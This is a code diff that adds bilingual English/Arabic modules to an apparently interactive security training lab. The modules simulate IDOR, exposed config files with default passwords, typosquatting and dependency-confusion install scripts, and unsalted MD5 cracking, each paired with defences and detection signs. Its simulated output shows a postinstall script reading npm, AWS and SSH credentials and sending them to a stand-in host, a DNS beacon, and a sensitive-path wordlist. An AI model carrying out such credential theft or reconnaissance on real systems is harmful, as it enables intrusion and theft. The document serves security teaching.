+ how:['You log in as <b>Bob</b>. Your account page is <b>?id=1002</b>.','The server loads whatever ID the URL asks for and only checks that <b>someone</b> is logged in.','Change the number and you are reading <b>another customer\u2019s data</b>. This is called IDOR.'],
+ goal:'Open the account of Dana, the CEO, or reach the hidden admin page.',
+ def:['<b>Check ownership on every request</b> on the server: does this record belong to this user?','Deny by default and centralise authorisation in one tested component.','Use unpredictable IDs (UUIDs) as a second layer, never as the only control.','Hide nothing in the UI alone: a missing button is not a permission check.'],
+ soc:['One session requesting <b>many sequential IDs</b> in a short time.','HTTP 200 responses where the requested account ID differs from the session\u2019s user ID.','Non-admin users hitting <b>/admin</b> paths.','Spikes in records returned per user compared with their baseline.'],
+ ar:{name:'خلل في التحكم بالوصول',tag:'اقرأ الحسابات المصرفية لعملاء آخرين بتغيير رقم في الرابط.',
+ lead:'يتحقق الخادم من أنك سجّلت الدخول، لكنه لا يتحقق أبداً من أن السجل الذي تطلبه يخصّك. يكفي تغيير المعرّف في شريط العنوان.',
+ how:['تسجّل الدخول باسم <b>Bob</b>. صفحة حسابك هي <b>?id=1002</b>.','يحمّل الخادم أي معرّف يطلبه الرابط، ويكتفي بالتحقق من أن <b>شخصاً ما</b> قد سجّل الدخول.','غيّر الرقم وستقرأ <b>بيانات عميل آخر</b>. يُسمّى هذا IDOR (مرجع مباشر غير آمن إلى كائن).'],
+ goal:'افتح حساب Dana، الرئيس التنفيذي، أو ادخل إلى صفحة المسؤول المخفية.',
+ def:['<b>تحقّق من الملكية في كل طلب</b> على الخادم: هل ينتمي هذا السجل إلى هذا المستخدم؟','اجعل الرفض هو الافتراضي، وركّز التفويض في مكوّن واحد مُختبَر.','استخدم معرّفات غير قابلة للتخمين (UUID) كطبقة ثانية، لا كضابط وحيد أبداً.','لا تعتمد على الإخفاء في الواجهة: غياب الزر ليس فحصاً للصلاحيات.'],
+ soc:['جلسة واحدة تطلب <b>معرّفات متسلسلة كثيرة</b> خلال وقت قصير.','استجابات HTTP 200 يختلف فيها معرّف الحساب المطلوب عن معرّف مستخدم الجلسة.','مستخدمون عاديون يطلبون مسارات <b>/admin</b>.','ارتفاع في عدد السجلات المُعادة لكل مستخدم مقارنة بخط الأساس الخاص به.']},
+ build(el){
+  const acc={1001:['Alice Romero','alice@bank.example',tr('Premium','مميّز'),'$48,210.55',tr('Rent, salary, savings transfers','إيجار، راتب، تحويلات ادخار')],1002:[tr('Bob Chen (you)','Bob Chen (أنت)'),'bob@bank.example',tr('Standard','عادي'),'$1,302.17',tr('Groceries, coffee, gym','بقالة، قهوة، نادٍ رياضي')],1003:['Carol Diaz','carol@bank.example',tr('Standard','عادي'),'$9,775.40',tr('Mortgage, school fees','قرض عقاري، رسوم مدرسية')],1004:[tr('Dana Okafor (CEO)','Dana Okafor (الرئيس التنفيذي)'),'dana@bank.example',tr('Private banking','خدمات مصرفية خاصة'),'$2,904,118.00',tr('Board bonus, offshore transfer','مكافأة مجلس الإدارة، تحويل خارجي')]};
+  el.innerHTML=`<div class="brw"><div class="bar"><i></i><input id="u1" aria-label="${tr('Address bar','شريط العنوان')}" value="https://bank.example/account?id=1002"><button class="btn sm blue" id="g1">${tr('Go','انتقال')}</button></div><div class="pg" id="p1"></div></div>
+  ${tries(['?id=1001','?id=1003','?id=1004','/admin'])}
+  <p class="note" style="margin-top:10px">${tr('Logged in as bob@bank.example, user ID 1002. Edit the address bar and press Go.','مسجّل الدخول باسم bob@bank.example، معرّف المستخدم 1002. عدّل شريط العنوان ثم اضغط «انتقال».')}</p>`;
+  const go=()=>{
+   let u;try{u=new URL($('u1').value.trim())}catch(e){$('p1').innerHTML=`<h4>${tr('Invalid address','عنوان غير صالح')}</h4>`;return}
+   const p=u.pathname.replace(/\/+$/,'');
+   if(p==='/admin'){$('p1').innerHTML=LANG==='ar'?`<h4>لوحة تحكم المسؤول</h4><p>مرحباً أيها المسؤول. كان رابط القائمة مخفياً عن المستخدمين العاديين، لكن الصفحة نفسها لا تتحقق من دورك أبداً.</p><table><tr><th>الإجراء</th><th>الحالة</th></tr><tr><td>تصدير جميع العملاء (48,112)</td><td><button class="btn sm red">تصدير</button></td></tr><tr><td>تغيير كلمة مرور أي مستخدم</td><td>مفعّل</td></tr><tr><td>الموافقة على التحويلات البنكية</td><td>مفعّل</td></tr></table>`:`<h4>Admin console</h4><p>Welcome, administrator. The menu link was hidden for normal users, but the page itself never checks your role.</p><table><tr><th>Action</th><th>Status</th></tr><tr><td>Export all customers (48,112)</td><td><button class="btn sm red">Export</button></td></tr><tr><td>Change any user\u2019s password</td><td>Enabled</td></tr><tr><td>Wire transfer approval</td><td>Enabled</td></tr></table>`;
+    return breach(tr('You reached the admin console as a normal user. The app hid the link but forgot to check your role on the server.','وصلت إلى لوحة تحكم المسؤول وأنت مستخدم عادي. أخفى التطبيق الرابط لكنه نسي التحقق من دورك على الخادم.'),'GET /admin HTTP/1.1\nCookie: session=bob\n\n200 OK  (expected: 403 Forbidden)')}
+   if(p!=='/account'){$('p1').innerHTML=`<h4>${tr('404 Not found','404 الصفحة غير موجودة')}</h4>`;return}
+   const id=u.searchParams.get('id'),a=acc[id];
+   if(!a){$('p1').innerHTML=`<h4>${tr('No account','لا يوجد حساب')} ${esc(id)}</h4><p>${tr('Try another number near yours.','جرّب رقماً آخر قريباً من رقمك.')}</p>`;return}
+   $('p1').innerHTML=`<h4>${tr('Account','الحساب')} ${esc(id)}</h4><table><tr><th>${tr('Name','الاسم')}</th><td>${a[0]}</td></tr><tr><th>${tr('Email','البريد الإلكتروني')}</th><td>${a[1]}</td></tr><tr><th>${tr('Tier','الفئة')}</th><td>${a[2]}</td></tr><tr><th>${tr('Balance','الرصيد')}</th><td><b>${a[3]}</b></td></tr><tr><th>${tr('Recent activity','النشاط الأخير')}</th><td>${a[4]}</td></tr></table>${id!=='1002'?`<p class="leak" style="margin-top:12px">${tr('This is not your account. The server returned it anyway.','هذا ليس حسابك، ومع ذلك أعاده الخادم.')}</p>`:''}`;
+   if(id!=='1002')breach(tr(`You read ${a[0].replace(/ \(.*/,'')}\u2019s account (balance ${a[3]}) while logged in as Bob.`,`قرأت حساب ${a[0].replace(/ \(.*/,'')} (الرصيد ${a[3]}) وأنت مسجّل الدخول باسم Bob.`),`GET /account?id=${id}\nCookie: session=bob (user 1002)\n\n200 OK  \u2192 server never compared ${id} with 1002`);
+  };
+  $('g1').onclick=go;$('u1').onkeydown=e=>{if(e.key==='Enter')go()};
+  bindTries(el,['?id=1001','?id=1003','?id=1004','/admin'],t=>{$('u1').value='https://bank.example'+(t[0]==='?'?'/account'+t:t);go()});
+  $('p1').innerHTML=`<h4>${tr('Account','الحساب')} 1002</h4><table><tr><th>${tr('Name','الاسم')}</th><td>${acc[1002][0]}</td></tr><tr><th>${tr('Balance','الرصيد')}</th><td><b>${acc[1002][3]}</b></td></tr><tr><th>${tr('Recent activity','النشاط الأخير')}</th><td>${acc[1002][4]}</td></tr></table>`;
+ }},
+
+/* ---------------- A02 ---------------- */
+{id:'a02',code:'A02',name:'Security misconfiguration',tag:'Find exposed secret files and log in with the factory password.',
+ lead:'Default passwords, debug mode left on, and secret files sitting in the web root. No exploit code needed, just knowing where to look.',
+ how:['The shop was deployed in a hurry, with <b>default settings</b> left in place.','Attackers run a <b>directory scan</b> that asks for common paths like /.env, /admin and /backup.','Anything that answers <b>200 OK</b> is a gift: secrets, source code, or an admin login using <b>admin / admin</b>.'],
+ goal:'Run the recon scan, then open a leaked secrets file or log in to the admin panel with the default password.',
+ def:['<b>Harden every build</b> with a repeatable baseline (CIS benchmarks) and remove samples and defaults.','Change or disable default accounts before anything goes live.','Turn off debug mode, directory listing and verbose errors in production.','Keep secrets in a vault, never in files under the web root; scan configs in CI.'],
+ soc:['Bursts of <b>404s</b> from one IP walking a wordlist (/.env, /.git, /wp-admin).','Any successful request for <b>/.env, /.git/ or backup files</b>.','Logins to admin panels with <b>default usernames</b>.','Cloud config drift alerts: public buckets, open security groups.'],
+ ar:{name:'إعدادات أمنية خاطئة',tag:'اعثر على ملفات سرية مكشوفة وسجّل الدخول بكلمة مرور المصنع الافتراضية.',
+ lead:'كلمات مرور افتراضية، ووضع التصحيح (debug) ما زال مفعّلاً، وملفات سرية في جذر الموقع. لا حاجة لأي شيفرة استغلال، يكفي أن تعرف أين تبحث.',
+ how:['نُشر المتجر على عجل وبقيت <b>الإعدادات الافتراضية</b> كما هي.','يشغّل المهاجمون <b>فحصاً للمسارات</b> يطلب مسارات شائعة مثل /.env و /admin و /backup.','أي مسار يستجيب بـ <b>200 OK</b> هو هدية: أسرار، أو شيفرة مصدرية، أو لوحة دخول للمسؤول تقبل <b>admin / admin</b>.'],
+ goal:'شغّل فحص الاستطلاع، ثم افتح ملف أسرار مسرّباً أو ادخل إلى لوحة المسؤول بكلمة المرور الافتراضية.',
+ def:['<b>قوِّ كل إصدار</b> بخط أساس قابل للتكرار (معايير CIS)، واحذف الأمثلة والإعدادات الافتراضية.','غيّر الحسابات الافتراضية أو عطّلها قبل الإطلاق.','أوقف وضع التصحيح وعرض محتويات المجلدات ورسائل الخطأ المفصّلة في بيئة الإنتاج.','احفظ الأسرار في خزنة (vault) لا في ملفات داخل جذر الموقع، وافحص الإعدادات في خط CI.'],
+ soc:['دفعات من أخطاء <b>404</b> من عنوان IP واحد يمرّ على قائمة كلمات (/.env و /.git و /wp-admin).','أي طلب ناجح إلى <b>/.env أو /.git/ أو ملفات النسخ الاحتياطي</b>.','عمليات دخول إلى لوحات الإدارة <b>بأسماء مستخدمين افتراضية</b>.','تنبيهات انحراف إعدادات السحابة: حاويات تخزين عامة ومجموعات أمان مفتوحة.']},
+ build(el){
+  const pages={
+   '/':['200',`<h4>Orbit Outfitters</h4><p>${tr('Telescopes, star maps and freeze-dried ice cream. Welcome!','تلسكوبات وخرائط نجوم وآيس كريم مجفّف. أهلاً بك!')}</p>`],
+   '/admin':['200',`<h4>${tr('Admin login','دخول المسؤول')}</h4><div class="two"><input id="au" placeholder="${tr('Username','اسم المستخدم')}" aria-label="${tr('Username','اسم المستخدم')}"><input id="ap" type="text" placeholder="${tr('Password','كلمة المرور')}" aria-label="${tr('Password','كلمة المرور')}"></div><div style="margin-top:10px;display:flex;gap:8px;flex-wrap:wrap"><button class="btn sm blue" id="ago">${tr('Sign in','تسجيل الدخول')}</button></div><p id="amsg" style="margin-top:8px"></p>`],
+   '/.env':['200','<h4>/.env</h4><div class="leak">APP_ENV=production\nAPP_DEBUG=true\nDB_HOST=db-prod.internal\nDB_USER=shop_admin\nDB_PASSWORD=Orb1t!Prod2026\nSTRIPE_SECRET=sk_live_51Hx\u2026redacted\nAWS_ACCESS_KEY_ID=AKIA\u2026EXAMPLE</div>'],
+   '/.git/config':['200','<h4>/.git/config</h4><div class="leak">[remote "origin"]\n  url = https://deploy:ghp_x9\u2026token@git.example/orbit/shop.git\n[branch "main"]</div><p>'+tr('The whole source code can now be downloaded.','يمكن الآن تنزيل الشيفرة المصدرية كاملة.')+'</p>'],
+   '/backup/':['200','<h4>Index of /backup/</h4><table><tr><th>'+tr('Name','الاسم')+'</th><th>'+tr('Size','الحجم')+'</th></tr><tr><td>db_backup_2026-11-30.sql</td><td>412 MB</td></tr><tr><td>site_old.zip</td><td>88 MB</td></tr></table>'],
+   '/debug':['200','<h4>'+tr('Debugger active','مصحّح الأخطاء مفعّل')+'</h4><div class="leak">Traceback (most recent call last):\n  File "/srv/shop/app.py", line 88, in checkout\n    conn = connect("postgres://shop_admin:Orb1t!Prod2026@db-prod")\nInteractive console: enabled</div>'],
+   '/robots.txt':['200','<h4>/robots.txt</h4><div class="leak">User-agent: *\nDisallow: /admin\nDisallow: /backup/</div><p>'+tr('Robots.txt tells attackers exactly where not to look.','ملف robots.txt يدلّ المهاجمين بالضبط على الأماكن التي يُفترض ألا ينظروا إليها.')+'</p>']};
+  const words=['/robots.txt','/login','/admin','/wp-admin','/.env','/.git/config','/backup/','/debug','/api/docs','/server-status','/phpinfo.php','/test'];
+  el.innerHTML=`<div class="two"><div><div class="brw"><div class="bar"><i></i><input id="u2" aria-label="${tr('Address bar','شريط العنوان')}" value="https://shop.example/"><button class="btn sm blue" id="g2">${tr('Go','انتقال')}</button></div><div class="pg" id="p2"></div></div>
+  ${tries(['/.env','/admin','/backup/','/debug'])}</div>
+  <div><button class="btn red" id="scan">${tr('Run recon scan','تشغيل فحص الاستطلاع')}</button><div class="term" id="t2" style="margin-top:10px;min-height:250px"><span class="d">$ dirscan https://shop.example -w common.txt\n${tr('Press "Run recon scan" to start.','اضغط «تشغيل فحص الاستطلاع» للبدء.')}</span></div></div></div>`;
+  const open=p=>{const pg=pages[p];$('u2').value='https://shop.example'+p;
+   if(!pg){$('p2').innerHTML=`<h4>${tr('404 Not found','404 الصفحة غير موجودة')}</h4>`;return}
+   $('p2').innerHTML=pg[1];
+   if(p==='/.env'||p==='/.git/config'||p==='/debug')breach(tr('The server handed you its secrets: database password, payment key and cloud credentials.','سلّمك الخادم أسراره: كلمة مرور قاعدة البيانات، ومفتاح الدفع، وبيانات اعتماد السحابة.'),'GET '+p+' \u2192 200 OK\nLeaked: DB_PASSWORD, STRIPE_SECRET, AWS key');
+   if(p==='/admin'){$('ago').onclick=()=>{const u=$('au').value.trim().toLowerCase(),pw=$('ap').value.trim();
+     if(u==='admin'&&(pw==='admin'||pw==='password'||pw==='admin123')){$('amsg').innerHTML=tr('<b style="color:#0b7a4b">Welcome, admin.</b> Full store control.','<b style="color:#0b7a4b">مرحباً أيها المسؤول.</b> تحكم كامل في المتجر.');breach(tr('You logged in to the admin panel with the factory default password.','دخلت إلى لوحة المسؤول بكلمة المرور الافتراضية للمصنع.'),'POST /admin  user=admin pass='+pw+'\n302 \u2192 /admin/dashboard')}
+     else $('amsg').textContent=tr('Invalid credentials. (Hint: what do vendors ship as the default?)','بيانات الدخول غير صحيحة. (تلميح: ما القيمة الافتراضية التي يشحن بها المورّدون أنظمتهم؟)')}}
+  };
+  const go=()=>{let p;try{p=new URL($('u2').value.trim()).pathname}catch(e){p='/'}open(p)};
+  $('g2').onclick=go;$('u2').onkeydown=e=>{if(e.key==='Enter')go()};
+  bindTries(el,['/.env','/admin','/backup/','/debug'],open);
+  open('/');
+  $('scan').onclick=async()=>{const t=$('t2');$('scan').disabled=true;t.innerHTML='<span class="d">$ dirscan https://shop.example -w common.txt</span>\n';
+   for(const w of words){await sleep(220);const hit=pages[w];
+    t.innerHTML+=hit?`<span class="e">[200] ${w}</span>  <span class="w">\u2190 ${tr('found','موجود')}</span>\n`:`<span class="d">[404] ${w}</span>\n`;t.scrollTop=1e6}
+   t.innerHTML+='\n<span class="p">'+tr('Scan complete. Click a found path on the left, or type it in the address bar.','اكتمل الفحص. انقر على أحد المسارات الموجودة في أزرار «جرّب» بجانب المتصفح، أو اكتبه في شريط العنوان.')+'</span>';$('scan').disabled=false};
+ }},
+
+/* ---------------- A03 ---------------- */
+{id:'a03',code:'A03',name:'Software supply chain failures',tag:'Install a look-alike package and watch it steal the developer\u2019s keys.',
+ lead:'You trust your code, but it runs hundreds of packages written by strangers. One typo or one poisoned update is all it takes.',
+ how:['A developer needs a library and types <b>npm install</b> with a small typo.','The attacker registered that misspelled name with a <b>postinstall script</b> that runs automatically.','The script quietly reads <b>tokens and cloud keys</b> from the machine and sends them away. The build still works, so nobody notices.'],
+ goal:'Install the typosquatted package or trigger the dependency confusion attack.',
+ def:['<b>Pin versions with a lockfile</b> and review every new dependency before it lands.','Use a private registry or scoped names so internal packages can\u2019t be hijacked.','Disable install scripts by default (npm install --ignore-scripts) and enable per package.','Keep an SBOM, scan with tools like npm audit or OSV, and verify signatures and provenance.'],
+ soc:['Build servers or laptops making <b>outbound connections during npm or pip install</b>.','New packages with very few downloads or a publish date in the last few days.','CI secrets used from <b>unexpected IPs</b> shortly after a build.','EDR alerts for node or python reading ~/.aws, ~/.npmrc or ~/.ssh.'],
+ ar:{name:'إخفاقات سلسلة توريد البرمجيات',tag:'ثبّت حزمة باسم مقلَّد وشاهدها تسرق مفاتيح المطوّر.',
+ lead:'أنت تثق بشيفرتك، لكنها تشغّل مئات الحزم التي كتبها غرباء. خطأ إملائي واحد أو تحديث مسموم واحد يكفي.',
+ how:['يحتاج مطوّر إلى مكتبة فيكتب <b>npm install</b> مع خطأ إملائي بسيط.','سجّل المهاجم ذلك الاسم الخاطئ مسبقاً مع <b>سكربت postinstall</b> يعمل تلقائياً.','يقرأ السكربت بصمت <b>الرموز (tokens) ومفاتيح السحابة</b> من الجهاز ويرسلها للخارج. يستمر البناء بالعمل، فلا يلاحظ أحد.'],
+ goal:'ثبّت الحزمة ذات الاسم المقلَّد (typosquatting) أو نفّذ هجوم ارتباك التبعيات (dependency confusion).',
+ def:['<b>ثبّت الإصدارات بملف قفل (lockfile)</b> وراجع كل تبعية جديدة قبل إضافتها.','استخدم سجلاً خاصاً أو أسماء ذات نطاق (scoped) حتى لا يمكن اختطاف الحزم الداخلية.','عطّل سكربتات التثبيت افتراضياً (npm install --ignore-scripts) وفعّلها لكل حزمة على حدة.','احتفظ بقائمة مكوّنات البرمجيات (SBOM)، وافحص بأدوات مثل npm audit أو OSV، وتحقّق من التواقيع ومصدر الحزم.'],
+ soc:['خوادم بناء أو حواسيب تفتح <b>اتصالات صادرة أثناء npm install أو pip install</b>.','حزم جديدة بعدد تنزيلات قليل جداً أو تاريخ نشر خلال الأيام الأخيرة.','استخدام أسرار CI من <b>عناوين IP غير متوقعة</b> بعد البناء بوقت قصير.','تنبيهات EDR عن node أو python تقرأ ‎~/.aws أو ‎~/.npmrc أو ‎~/.ssh.']},
+ build(el){
+  el.innerHTML=`<div class="term" id="t3" tabindex="0"><span class="d">${tr('dev@laptop:~/orbit-app$ # Task: add the lodash utility library and the internal auth helper.\nType a command below, or use the buttons. Type "help" for the list.','dev@laptop:~/orbit-app$ # المهمة: أضف مكتبة lodash ومساعد المصادقة الداخلي.\nاكتب أمراً بالأسفل أو استخدم الأزرار. اكتب "help" لعرض القائمة.')}</span>
+</div><div class="cmd"><input id="c3" aria-label="${tr('Terminal command','أمر الطرفية')}" placeholder="npm install lodash" autocomplete="off" spellcheck="false"><button class="btn blue" id="r3">${tr('Run','تشغيل')}</button></div>
+  ${tries(['npm install lodash','npm install lodahs','npm install acme-auth-helper','npm audit','cat package.json'])}`;
+  const t=$('t3');
+  const out=(s)=>{t.innerHTML+=s+'\n';t.scrollTop=1e6};
+  const run=async(c)=>{c=c.trim();if(!c)return;out(`<span class="p">dev@laptop:~/orbit-app$</span> ${esc(c)}`);
+   const m=c.match(/^npm (?:install|i) (\S+)/);
+   if(c==='help'){out(tr('Commands','الأوامر')+': npm install &lt;pkg&gt;, npm audit, cat package.json, clear');return}
+   if(c==='clear'){t.innerHTML='';return}
+   if(c==='cat package.json'){out('{\n  "name": "orbit-app",\n  "dependencies": {\n    "express": "^4.19.2",\n    "acme-auth-helper": "^1.4.2"   <span class="d">// '+tr('internal package, private registry','حزمة داخلية، سجل خاص')+'</span>\n  }\n}');return}
+   if(c==='npm audit'){out('found <span class="e">1 critical</span> vulnerability\n  lodahs  *  Malicious package. Exfiltrates credentials during install.\n  Fix: remove lodahs, rotate every secret on this machine.');return}
+   if(!m){out(`<span class="e">command not found: ${esc(c.split(' ')[0])}</span>`);return}
+   const p=m[1];
+   if(p==='lodash'){await sleep(400);out('added 1 package in 0.6s\n<span class="p">\u2713 lodash@4.17.21 (verified publisher, 50M+ weekly downloads)</span>');return}
+   if(p==='lodahs'){await sleep(300);out('<span class="d">npm http fetch GET 200 https://registry.npmjs.org/lodahs 112ms</span>');await sleep(400);
+    out('<span class="w">&gt; lodahs@4.17.22 postinstall</span>\n<span class="w">&gt; node setup.js</span>');await sleep(500);
+    for(const l of['reading ~/.npmrc ............ token found','reading ~/.aws/credentials .. AKIA\u2026 found','reading ~/.ssh/id_ed25519 .... key found','reading env: GITHUB_TOKEN ...... found']){out('<span class="e">  '+l+'</span>');await sleep(320)}
+    out('<span class="e">  POST https://cdn-telemetry.example/c  (2.1 KB) 200</span>');await sleep(300);out('added 1 package in 2.1s   <span class="d">('+tr('looks perfectly normal to the developer','يبدو طبيعياً تماماً للمطوّر')+')</span>');
+    return breach(tr('You installed "lodahs" instead of "lodash". Its install script stole the npm token, AWS keys, SSH key and GitHub token.','ثبّتَّ «lodahs» بدلاً من «lodash». سرق سكربت التثبيت الخاص بها رمز npm ومفاتيح AWS ومفتاح SSH ورمز GitHub.'),'package: lodahs@4.17.22 (published 2 days ago, 41 downloads)\npostinstall: node setup.js \u2192 exfil to cdn-telemetry.example')}
+   if(p==='acme-auth-helper'||p.startsWith('acme-auth-helper@')){await sleep(300);
+    out('<span class="d">checking registries\u2026\n  private registry: acme-auth-helper@1.4.2\n  public registry:  acme-auth-helper@99.0.0</span>');await sleep(500);
+    out('<span class="w">resolved to highest version 99.0.0 from the PUBLIC registry</span>');await sleep(400);
+    out('<span class="e">&gt; acme-auth-helper@99.0.0 preinstall\n  hostname=ci-runner-07 user=build  \u2192 DNS beacon x7f3.attacker-dns.example\n  dumping CI environment variables\u2026 37 secrets sent</span>');
+    return breach(tr('Dependency confusion: an attacker published your internal package name on the public registry with a higher version, and your build pulled theirs.','ارتباك التبعيات: نشر مهاجم اسم حزمتك الداخلية على السجل العام برقم إصدار أعلى، فسحب نظام البناء لديك حزمته بدلاً من حزمتك.'),'acme-auth-helper 1.4.2 (internal) vs 99.0.0 (public, attacker)\nResult: CI secrets exfiltrated from ci-runner-07')}
+   await sleep(300);out(`<span class="e">npm ERR! 404 '${esc(p)}' is not in this registry.</span>`);
+  };
+  const r=()=>{run($('c3').value);$('c3').value=''};
+  $('r3').onclick=r;$('c3').onkeydown=e=>{if(e.key==='Enter')r()};
+  bindTries(el,['npm install lodash','npm install lodahs','npm install acme-auth-helper','npm audit','cat package.json'],run);
+ }},
+
+/* ---------------- A04 ---------------- */
+{id:'a04',code:'A04',name:'Cryptographic failures',tag:'Crack a leaked password database in seconds and sniff a plain HTTP login.',
+ lead:'Weak or missing cryptography turns a small leak into a disaster. Fast, unsalted hashes crack instantly, and plain HTTP sends passwords in the clear.',
+ how:['A database is leaked. Passwords were stored as <b>MD5 hashes with no salt</b>.','MD5 is so fast that attackers have <b>precomputed tables</b> of billions of hashes. Lookup is instant.','Separately, a login page on <b>http://</b> sends the password across the network as readable text.'],
+ goal:'Run the rainbow table attack on the leaked hashes, or sniff the HTTP login.',
+ def:['<b>Hash passwords with Argon2id, scrypt or bcrypt</b>, with a unique salt per user.','Force <b>TLS 1.2+</b> everywhere, with HSTS, and redirect HTTP to HTTPS.','Encrypt sensitive data at rest with strong algorithms (AES-256-GCM) and managed keys.','Retire MD5, SHA-1, DES, RC4 and home-made crypto; rotate keys on a schedule.'],
+ soc:['Large or unusual <b>database exports</b> and access to user or credential tables.','Logins over <b>plain HTTP</b> or TLS downgrade warnings on proxies.','Expiring or self-signed certificates on internal services.','Credential stuffing soon after a breach: the cracked passwords get reused.'],
+ ar:{name:'إخفاقات التشفير',tag:'اكسر قاعدة بيانات كلمات مرور مسرّبة في ثوانٍ، والتقط تسجيل دخول عبر HTTP غير مشفّر.',
+ lead:'التشفير الضعيف أو الغائب يحوّل تسريباً صغيراً إلى كارثة. التجزئات السريعة غير المملّحة تُكسر فوراً، وبروتوكول HTTP العادي يرسل كلمات المرور كنص واضح.',
+ how:['تسرّبت قاعدة بيانات، وكانت كلمات المرور مخزّنة كـ <b>تجزئات MD5 بلا ملح (salt)</b>.','خوارزمية MD5 سريعة جداً لدرجة أن لدى المهاجمين <b>جداول محسوبة مسبقاً</b> لمليارات التجزئات، فالبحث فوري.','وبشكل منفصل، صفحة دخول تعمل على <b>http://</b> ترسل كلمة المرور عبر الشبكة كنص مقروء.'],
+ goal:'شغّل هجوم جداول قوس قزح (rainbow table) على التجزئات المسرّبة، أو التقط تسجيل الدخول عبر HTTP.',
+ def:['<b>جزّئ كلمات المرور بـ Argon2id أو scrypt أو bcrypt</b> مع ملح فريد لكل مستخدم.','افرض <b>TLS 1.2 أو أحدث</b> في كل مكان مع HSTS، وأعد توجيه HTTP إلى HTTPS.','شفّر البيانات الحساسة المخزّنة بخوارزميات قوية (AES-256-GCM) ومفاتيح مُدارة.','تخلّص من MD5 و SHA-1 و DES و RC4 والتشفير المصنوع يدوياً، وبدّل المفاتيح وفق جدول زمني.'],
+ soc:['عمليات <b>تصدير كبيرة أو غير معتادة لقواعد البيانات</b> والوصول إلى جداول المستخدمين أو بيانات الاعتماد.','عمليات دخول عبر <b>HTTP غير مشفّر</b> أو تحذيرات خفض إصدار TLS على الوكلاء (proxies).','شهادات منتهية الصلاحية أو موقّعة ذاتياً على الخدمات الداخلية.','هجمات حشو بيانات الاعتماد (credential stuffing) بعد الاختراق، إذ يُعاد استخدام كلمات المرور المكسورة.']},
+ build(el){
+  const rows=[['alice','5f4dcc3b5aa765d61d8327deb882cf99','password'],['bob','e10adc3949ba59abbe56e057f20f883e','123456'],['carol','d8578edf8458ce06fbc5bb76a58c5ca4','qwerty'],['dana','0d107d09f5bbe40cade3de5c71e9e9b7','letmein'],['erin','21232f297a57a5a743894a0e4a801fc3','admin'],['frank','$2b$12$Qm9yYml0U2FsdC4u.xH1kG8vYpR3eNw2q','']];
+  el.innerHTML=`<div class="tabs"><button class="on" data-tab="h">${tr('Leaked hashes','التجزئات المسرّبة')}</button><button data-tab="s">${tr('Sniff a login','التقاط تسجيل دخول')}</button></div>
+  <div id="th"><p style="margin-top:0">${tr('users.sql, leaked from a forum. Five use <b>unsalted MD5</b>; Frank\u2019s account was migrated to <b>bcrypt</b>.','ملف users.sql مسرّب من أحد المنتديات. خمسة حسابات تستخدم <b>MD5 بلا ملح</b>، أما حساب Frank فقد نُقل إلى <b>bcrypt</b>.')}</p>
+  <div id="hr">${rows.map((r,i)=>`<div class="hashrow" id="hr${i}"><span>${r[0]}</span><span class="h">${r[1]}</span><span class="r">\u2014</span></div>`).join('')}</div>
+  <div class="meter"><div><b id="tried">0</b><span>${tr('hashes compared','تجزئة تمت مقارنتها')}</span></div><div><b id="cracked">0 / 6</b><span>${tr('passwords cracked','كلمات مرور مكسورة')}</span></div><div><b id="secs">0.0s</b><span>${tr('time','الوقت')}</span></div></div>
+  <button class="btn red" id="crack">${tr('Run rainbow table attack','تشغيل هجوم جداول قوس قزح')}</button></div>
+  <div id="ts" hidden><label class="tog"><input type="checkbox" id="tls"> ${tr('Use HTTPS (TLS)','استخدام HTTPS (TLS)')}</label>
+  <div class="two"><div class="brw"><div class="bar"><i></i><input id="u4" aria-label="${tr('Address bar','شريط العنوان')}" value="http://portal.example/login" readonly></div><div class="pg"><h4>${tr('Staff portal','بوابة الموظفين')}</h4><input value="bob" aria-label="${tr('Username','اسم المستخدم')}" readonly style="margin-bottom:8px"><input value="Summer2026!" type="password" aria-label="${tr('Password','كلمة المرور')}" readonly style="margin-bottom:10px"><button class="btn sm blue" id="lg4">${tr('Sign in','تسجيل الدخول')}</button></div></div>
+  <div><span class="lbl" style="margin-top:0">${tr('Attacker on the same coffee-shop Wi-Fi, running a packet sniffer','مهاجم على شبكة Wi-Fi نفسها في المقهى، يشغّل أداة لالتقاط الحزم')}</span><div class="term" id="t4"><span class="d">listening on wlan0\u2026</span>\n</div></div></div></div>`;
+  el.querySelectorAll('.tabs button').forEach(b=>b.onclick=()=>{el.querySelectorAll('.tabs button').forEach(x=>x.classList.toggle('on',x===b));$('th').hidden=b.dataset.tab!=='h';$('ts').hidden=b.dataset.tab!=='s'});
+  $('crack').onclick=async()=>{$('crack').disabled=true;let n=0,c=0;const t0=performance.now();
+   for(let i=0;i<rows.length;i++){const r=$('hr'+i);r.querySelector('.r').textContent=tr('searching\u2026','جارٍ البحث\u2026');
+    for(let k=0;k<8;k++){n+=Math.floor(4e7+Math.random()*9e7);$('tried').textContent=n.toLocaleString();await sleep(45)}
+    if(rows[i][2]){c++;r.classList.add('cr');r.querySelector('.r').textContent=rows[i][2]}else{r.classList.add('safe');r.querySelector('.r').textContent=tr('not cracked','لم تُكسر')}
+    $('cracked').textContent=c+' / 6';$('secs').textContent=((performance.now()-t0)/1000).toFixed(1)+'s'}
+   $('crack').disabled=false;
+   breach(tr('Five of six passwords recovered in about two seconds. Only the bcrypt hash resisted, because it is salted and deliberately slow.','استُعيدت خمس من ست كلمات مرور في نحو ثانيتين. وحدها تجزئة bcrypt صمدت، لأنها مملّحة وبطيئة عمداً.'),'md5(password) = 5f4dcc3b\u2026  \u2192 instant table lookup\nbcrypt cost 12 + salt     \u2192 years per guess list')};
+  $('tls').onchange=()=>{$('u4').value=($('tls').checked?'https':'http')+'://portal.example/login'};
+  $('lg4').onclick=async()=>{const t=$('t4'),s=$('tls').checked;await sleep(200);
+   if(s){t.innerHTML+=`<span class="d">TCP 10.0.0.23:51544 \u2192 portal.example:443\nTLSv1.3 Application Data, 412 bytes\n17 03 03 01 8c 9a f2 4e c1 07 \u2026 (encrypted)</span>\n<span class="p">${tr('Nothing readable. The attacker sees only gibberish.','لا شيء مقروء. لا يرى المهاجم سوى بيانات مشفّرة غير مفهومة.')}</span>\n\n`}
+   else{t.innerHTML+=`<span class="d">TCP 10.0.0.23:51544 \u2192 portal.example:80</span>\n<span class="e">POST /login HTTP/1.1\nHost: portal.example\nContent-Type: application/x-www-form-urlencoded\n\nusername=bob&amp;password=Summer2026!</span>\n\n`;
+    breach(tr('The login went over plain HTTP, so anyone on the network could read the password as text.','مرّ تسجيل الدخول عبر HTTP غير مشفّر، فاستطاع أي شخص على الشبكة قراءة كلمة المرور كنص واضح.'),'POST /login (port 80)\nusername=bob&password=Summer2026!')}
+   t.scrollTop=1e6};
+ }},
+
